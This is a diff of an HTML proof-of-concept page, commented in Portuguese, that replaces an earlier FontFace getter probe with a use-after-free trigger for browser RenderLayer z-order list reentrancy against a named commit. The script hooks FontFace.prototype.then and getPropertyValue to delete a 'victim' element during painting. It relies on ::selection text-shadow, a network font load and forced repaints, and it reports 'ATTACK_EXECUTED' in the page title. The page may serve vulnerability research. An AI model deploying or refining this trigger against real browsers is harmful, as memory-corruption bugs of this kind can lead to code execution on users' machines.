@@ -2,167 +2,223 @@
 <html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<title>Isolate V1 / V2</title>
+<title>UAF Test - RenderLayer z-order list reentrancy</title>
+<style>
+  body { margin: 20px; font-family: monospace; font-size: 14px; }
+
+  /* Stacking context com filhos em z-index negativo.
+     Ordem de pintura: painter (-2) → victim (-1). */
+  #container {
+    position: relative;
+    z-index: 1;
+    isolation: isolate;
+    width: 400px;
+    height: 220px;
+    border: 2px solid #333;
+    margin-bottom: 15px;
+    background: #f5f5f5;
+  }
+
+  /* VICTIM: irmão que será removido DURANTE a pintura do painter.
+     Sua remoção aciona dirtyZOrderLists() → clear() no Vector iterado. */
+  #victim {
+    position: absolute;
+    z-index: -1;
+    top: 10px;
+    left: 10px;
+    width: 120px;
+    height: 80px;
+    background: crimson;
+    color: white;
+    padding: 6px;
+    box-sizing: border-box;
+  }
+
+  /* PAINTER: pintado primeiro (z:-2). Seu ::selection resolve text-shadow
+     em 'ch', forçando cálculo de métricas de fonte durante o paint. */
+  #painter {
+    position: absolute;
+    z-index: -2;
+    top: 70px;
+    left: 100px;
+    width: 220px;
+    height: 90px;
+    background: royalblue;
+    color: white;
+    padding: 6px;
+    box-sizing: border-box;
+  }
+
+  /* Gatilho principal: text-shadow em 'ch' no ::selection */
+  #painter::selection {
+    background: yellow;
+    color: black;
+    text-shadow: 2ch 0 0 black;
+  }
+
+  #status {
+    padding: 10px;
+    background: #eee;
+    border: 1px solid #ccc;
+    white-space: pre-wrap;
+    max-height: 220px;
+    overflow: auto;
+    font-size: 12px;
+  }
+  button { padding: 6px 14px; margin: 3px; cursor: pointer; font-size: 13px; }
+</style>
 </head>
 <body>
-<div id="stage"></div>
-<div id="buttons"></div>
+
+<h3>UAF Test — RenderLayer::paintList (z-order list reentrancy)</h3>
+<p>Commit alvo: <code>0771dff3b3c8068e7807a97c70027ab6e0af99ea</code></p>
+
+<div id="container">
+  <div id="victim">VICTIM<br>z-index: -1</div>
+  <div id="painter">Texto do painter (z-index: -2) com ::selection + text-shadow: 2ch — deve acionar a reentrância durante a pintura.</div>
+</div>
+
+<button id="btn-manual">Trigger manual (remove victim)</button>
+<button id="btn-reset">Reset</button>
+
+<div id="status">Iniciando...</div>
 
 <script>
-'use strict';
+(function() {
+  'use strict';
 
-const buttonsDiv = document.getElementById('buttons');
-const stageEl = document.getElementById('stage');
+  var log = [];
+  var reentrancyTriggered = false;
+  var victimRemoved = false;
+  var attackMethod = 'none';
 
-function log(msg, level) {
-  console[level || 'log'](msg);
-}
+  function logMsg(msg) {
+    var t = new Date().toISOString().substr(11, 12);
+    log.push(t + ' ' + msg);
+    var el = document.getElementById('status');
+    if (el) el.textContent = log.join('\n');
+    console.log('[UAF-TEST] ' + msg);
+  }
 
-function makeContext(id) {
-  const fontName = 'iso_font_' + id;
+  function removeVictim(method) {
+    if (victimRemoved) return;
+    var v = document.getElementById('victim');
+    if (!v) return;
+    v.remove();
+    victimRemoved = true;
+    attackMethod = method;
+    logMsg('*** VICTIM REMOVED via ' + method + ' ***');
+  }
 
-  const target = document.createElement('div');
-  target.textContent = 'TEST';
-  target.style.fontFamily = fontName;
-  stageEl.appendChild(target);
+  // ============ 1. Selecionar o texto do painter ============
+  var painter = document.getElementById('painter');
+  function applySelection() {
+    var range = document.createRange();
+    range.selectNodeContents(painter);
+    var sel = window.getSelection();
+    sel.removeAllRanges();
+    sel.addRange(range);
+  }
+  applySelection();
+  logMsg('Selection applied');
 
-  const face = new FontFace(fontName, 'local("Helvetica")');
-  document.fonts.add(face);
+  // ============ 2. Trigger primário: FontFace.prototype.then getter ============
+  // Quando font.loaded resolve com o próprio FontFace, a Promise Resolution
+  // Procedure acessa Get(font, "then"). Se isso ocorrer DURANTE a pintura
+  // (porque ::selection + 'ch' forçou o carregamento), nosso getter executa
+  // sincronamente — momento exato para acionar dirtyZOrderLists().
+  var origThenDesc = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then');
+  logMsg('FontFace.then original: ' + (origThenDesc ? 'existe' : 'ausente'));
 
-  const ctx = {
-    id,
-    fontName,
-    target,
-    face,
-    getterFired: false,
-    fireStack: null,
-    origThen: null,
-    styleEls: [],
-    animations: [],
-
-    installGetter() {
-      // Nota: 'then' é herdado de Promise.prototype, então este descritor
-      // costuma ser undefined. Mantido para preservar o comportamento original.
-      ctx.origThen = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then');
-      Object.defineProperty(FontFace.prototype, 'then', {
-        configurable: true,
-        get() {
-          if (!ctx.getterFired) {
-            ctx.getterFired = true;
-            try { ctx.fireStack = (new Error()).stack || ''; } catch (e) {}
-            log('  > THEN GETTER FIRED');
-          }
-          return undefined;
-        }
-      });
-    },
-
-    materializeFace() {
-      try { void ctx.face.loaded; } catch (e) {}
-    },
-
-    addStyle(text) {
-      const s = document.createElement('style');
-      s.textContent = text;
-      document.head.appendChild(s);
-      ctx.styleEls.push(s);
-    },
-
-    cleanup() {
-      try {
-        if (ctx.origThen) Object.defineProperty(FontFace.prototype, 'then', ctx.origThen);
-        else delete FontFace.prototype.then;
-      } catch (e) {}
-      for (const anim of ctx.animations) {
-        try { anim.cancel(); } catch (e) {}
+  Object.defineProperty(FontFace.prototype, 'then', {
+    get: function() {
+      if (!reentrancyTriggered) {
+        reentrancyTriggered = true;
+        logMsg('*** THEN GETTER FIRED (reentrância detectada) ***');
+        removeVictim('FontFace.then');
       }
-      for (const s of ctx.styleEls) {
-        try { s.remove(); } catch (e) {}
+      if (origThenDesc) {
+        if (origThenDesc.get) return origThenDesc.get.call(this);
+        return origThenDesc.value;
       }
-      try { document.fonts.delete(ctx.face); } catch (e) {}
-      try { ctx.target.remove(); } catch (e) {}
+      return undefined; // FontFace não é thenable — comportamento original
+    },
+    configurable: true
+  });
+
+  // ============ 3. Trigger secundário: getPropertyValue ============
+  // Fires quando o motor lê o estilo computado de text-shadow durante paint.
+  var origGetProp = CSSStyleDeclaration.prototype.getPropertyValue;
+  CSSStyleDeclaration.prototype.getPropertyValue = function(prop) {
+    if (!reentrancyTriggered && (prop === 'text-shadow' || prop === 'text-shadow-color')) {
+      reentrancyTriggered = true;
+      logMsg('*** GETPROPERTYVALUE FIRED para ' + prop + ' ***');
+      removeVictim('getPropertyValue');
     }
+    return origGetProp.call(this, prop);
   };
 
-  return ctx;
-}
+  // ============ 4. Carregar FontFace via rede ============
+  // URL não-cacheada para garantir timing assíncrono (o carregamento
+  // precisa concluir DURANTE a pintura, não antes).
+  var font = new FontFace(
+    'UAFTestFont',
+    'url(https://fonts.gstatic.com/s/inter/v12/UcCO3FwrK3iLTeHuS_fvQtMwCp50KnMw2boKoduKmMEVuLyfAZ9hiA.woff2)'
+  );
+  document.fonts.add(font);
 
-function reportGetter(ctx) {
-  if (ctx.getterFired) {
-    log('  > getter fired');
-    if (ctx.fireStack) {
-      log('  > stack: ' + ctx.fireStack.split('\n').slice(0, 5).join(' | '));
+  // Aplicar família ao painter ANTES do load, para que ::selection precise dela
+  painter.style.fontFamily = 'UAFTestFont, monospace';
+
+  // ============ 5. Estratégia de timing ============
+  // 5a: iniciar load e pintar imediatamente (a janela de oportunidade é
+  //     entre o load() e a resolução da promise).
+  logMsg('Disparando font.load()...');
+  font.load().then(function() {
+    logMsg('font.load() resolvido (cadeia normal)');
+  }).catch(function(e) {
+    logMsg('font.load() falhou: ' + e);
+  });
+
+  // 5b: disparar document.fonts.load() também (outro caminho)
+  setTimeout(function() {
+    if (!reentrancyTriggered) {
+      document.fonts.load('1em UAFTestFont').then(function() {
+        logMsg('document.fonts.load() resolvido');
+      }).catch(function() {});
     }
-  } else {
-    log('  > getter did NOT fire', 'warn');
+  }, 50);
+
+  // 5c: múltiplas pinturas forçadas — cada uma recria a janela de
+  //     reentrância ao resolver ::selection
+  var attempts = 0;
+  function tick() {
+    attempts++;
+    if (attempts > 40) { logMsg('Ticks esgotados'); return; }
+    // Tocar estilo para forçar recálculo + repaint
+    var cur = painter.style.color;
+    painter.style.color = (cur === 'rgb(254, 254, 254)') ? 'rgb(255, 255, 255)' : 'rgb(254, 254, 254)';
+    applySelection();
+    requestAnimationFrame(tick);
   }
-}
+  requestAnimationFrame(tick);
 
-function finish(ctx) {
-  ctx.cleanup();
-}
+  // ============ 6. Controles manuais ============
+  document.getElementById('btn-manual').addEventListener('click', function() {
+    logMsg('Trigger manual clicado');
+    removeVictim('manual');
+  });
+  document.getElementById('btn-reset').addEventListener('click', function() { location.reload(); });
 
-// V1: WebAnimation + getKeyframes
-function runV1() {
-  const ctx = makeContext('V1_' + Date.now());
+  // ============ 7. Relatório ============
+  setTimeout(function() {
+    logMsg('=== FINAL: triggered=' + reentrancyTriggered +
+           ' | victimRemoved=' + victimRemoved +
+           ' | method=' + attackMethod + ' ===');
+    document.title = victimRemoved ? 'ATTACK_EXECUTED' : 'NO_ATTACK';
+  }, 6000);
 
-  const effect = new KeyframeEffect(ctx.target, [
-    { fontSize: '2ch' },
-    { fontSize: '4ch' }
-  ], { duration: 1000, fill: 'both' });
-
-  const animation = new Animation(effect, document.timeline);
-  animation.pause();
-  ctx.animations.push(animation);
-
-  ctx.installGetter();
-  ctx.materializeFace();
-
-  try {
-    effect.getKeyframes();
-  } catch (e) {
-    log('  > getKeyframes error: ' + e.message, 'warn');
-  }
-
-  reportGetter(ctx);
-  finish(ctx);
-}
-
-// V2: CSSAnimation + getAnimations + getKeyframes
-function runV2() {
-  const ctx = makeContext('V2_' + Date.now());
-
-  const animName = 'anim_' + ctx.id;
-  ctx.addStyle(`@keyframes ${animName} { from { font-size: 2ch; } to { font-size: 4ch; } }`);
-  ctx.target.style.animation = `${animName} 1s linear`;
-
-  ctx.installGetter();
-  ctx.materializeFace();
-
-  try {
-    const anims = ctx.target.getAnimations();
-    if (anims.length) {
-      ctx.animations.push(anims[0]);
-      anims[0].effect.getKeyframes();
-    }
-  } catch (e) {
-    log('  > error: ' + e.message, 'warn');
-  }
-
-  reportGetter(ctx);
-  finish(ctx);
-}
-
-// UI
-function addButton(label, handler) {
-  const b = document.createElement('button');
-  b.textContent = label;
-  b.onclick = handler;
-  buttonsDiv.appendChild(b);
-}
-
-addButton('[V1] WebAnimation getKeyframes (fontSize 2ch→4ch)', runV1);
-addButton('[V2] CSSAnimation getAnimations + getKeyframes (fontSize 2ch→4ch)', runV2);
+})();
 </script>
 </body>
 </html>
